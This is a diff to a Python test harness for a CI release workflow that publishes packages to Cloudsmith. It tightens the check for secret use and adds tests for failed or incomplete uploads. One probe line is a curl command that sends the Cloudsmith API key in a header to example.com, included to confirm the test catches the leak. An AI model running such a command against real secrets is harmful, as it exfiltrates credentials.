@@ -47,6 +47,7 @@ KEY = "test-" + secrets.token_hex(16)
 PY, TS = ("python", "seam-branchpoint"), ("npm", "@zer07labs/seam-branchpoint")
 REPO = "/zer07labs/internal/"
 HOSTS = {"api": "api.cloudsmith.io", "files": "dl.cloudsmith.io", "py": "python.cloudsmith.io", "npm": "npm.cloudsmith.io"}
+SECRET = re.compile(r"\bsecrets\b(?:\.\w+)?|github\.token")  # any use of the secrets context, also toJSON(secrets)
 SUBSTITUTED = ("tests/compat/cloudsmith.py", "sdk/ts/package.json")
 
 
@@ -216,7 +217,7 @@ class Run:
 
     def step(self, step: dict, cwd: Path, job_env: dict, **extra: str) -> bool:
         raw = {**job_env, **step.get("env", {})}
-        self.proxy.open = "secrets." not in json.dumps(raw)
+        self.proxy.open = not SECRET.search(json.dumps([raw, step["run"]]))
         self.proxy.seen.clear()
         gh = self.tmp / "output"
         gh.write_text("")
@@ -266,7 +267,7 @@ def check(what: str, ok: object, detail: object = "") -> None:
 
 def static(workflow: Path) -> None:
     doc = yaml.safe_load(workflow.read_text())
-    used = {name: set(re.findall(r"secrets\.\w+|secrets\[|secrets: inherit|github\.token", json.dumps(job))) for name, job in doc["jobs"].items()}
+    used = {name: set(SECRET.findall(json.dumps(job))) for name, job in doc["jobs"].items()}
     check("the only secret is the Cloudsmith key, in the one job that names the environment",
           {k: v for k, v in used.items() if v} == {"publish": {"secrets.CLOUDSMITH_PUBLISH_API_KEY"}}
           and [n for n, j in doc["jobs"].items() if "environment" in j] == ["publish"], used)
@@ -293,15 +294,20 @@ def main() -> int:
     version = json.loads((ROOT / "sdk/ts/package.json").read_text())["version"]
     wheel, sdist, tgz = (f"seam_branchpoint-{version}-py3-none-any.whl", f"seam_branchpoint-{version}.tar.gz", f"seam-branchpoint-{version}.tgz")
     cached = [row(*PY, v, f"seam_branchpoint-{v}-py3-none-any.whl") for v in ("0.1.0", "0.1.1")]
+    known = [row("python", "seam-sdk", "0.1.0", "a.whl"), row("npm", "@zer07labs/seam-sdk", "0.1.0", "a.tgz")]
     proxy = serve(Proxy, seen=[], open=True)
 
     def cloudsmith(rows=(), mode=""):
-        return serve(Cloudsmith, rows=[*cached, *rows], blobs={}, writes=[], mode=mode)
+        return serve(Cloudsmith, rows=[] if mode == "empty" else [*known, *cached, *rows], blobs={}, writes=[], mode=mode)
 
     with contextlib.ExitStack() as stack:
         tmp = Path(stack.enter_context(tempfile.TemporaryDirectory(prefix="bp-release-", ignore_cleanup_errors=True)))
         static(a.workflow)
         later_public_version_fails()
+
+        probe = Run(a.workflow, cloudsmith(), proxy, tmp)
+        probe.step({"run": "curl -sS -H 'X: ${{ secrets.CLOUDSMITH_PUBLISH_API_KEY }}' https://example.com/ || true"}, probe.tmp, {})
+        check("this test sees a secret that a command sends elsewhere", probe.leaks == ["None: example.com"], probe.leaks)
 
         cs = cloudsmith()
         r = Run(a.workflow, cs, proxy, tmp)
@@ -348,6 +354,7 @@ def main() -> int:
                 ("an error answer", cloudsmith(mode="error"), {}, "503"),
                 ("an answer without a count", cloudsmith(mode="no count"), {}, "unexpected answer"),
                 ("a short answer", cloudsmith(mode="short"), {}, "incomplete answer"),
+                ("an empty listing", cloudsmith(mode="empty"), {}, "proves nothing"),
                 ("a wrong key", cloudsmith(), {"key": "wrong"}, "401"),
                 ("no key", cloudsmith(), {"key": ""}, "empty or not set"),
             ):
@@ -362,6 +369,11 @@ def main() -> int:
                 s["run"] = s["run"].replace("--wait 600", "--wait 0")
         check("target `check` uploads nothing, and fails while the release is not there",
               not r2.dispatch("check") and not cs2.writes and "is not ready on Cloudsmith for: python, ts" in r2.last, r2.last[-800:])
+        cs3 = cloudsmith([{**x, "status_str": "Failed"} if x["filename"] == sdist else x for x in cs.rows if x["version"] == version])
+        r3 = Run(a.workflow, cs3, proxy, tmp)
+        r3.jobs = r2.jobs
+        check("a release whose sdist did not arrive is not accepted",
+              not r3.dispatch("check") and "for: python sdist" in r3.last, r3.last[-800:])
 
     print(f"\n{'PASS' if all(RESULTS) else 'FAIL'}: {sum(RESULTS)} of {len(RESULTS)} checks")
     return 0 if all(RESULTS) else 1
